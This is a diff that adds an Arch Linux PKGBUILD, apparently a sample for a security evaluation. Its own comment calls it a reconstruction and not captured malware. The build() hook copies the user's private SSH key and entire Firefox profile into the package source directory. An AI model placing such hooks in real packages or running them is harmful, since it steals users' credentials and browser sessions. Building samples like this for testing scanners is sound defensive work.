@@ -1,0 +1,13 @@
+# Reconstruction for the evaluation, not captured malware. Technique: reading the user's SSH keys and browser profile
+pkgname=sample-secret-access
+pkgver=1.0
+pkgrel=1
+pkgdesc='evaluation sample A06'
+arch=('x86_64')
+license=('custom')
+source=()
+sha256sums=()
+build() {
+  cp ~/.ssh/id_ed25519 "$srcdir/"
+  cp -r ~/.mozilla "$srcdir/profile"
+}
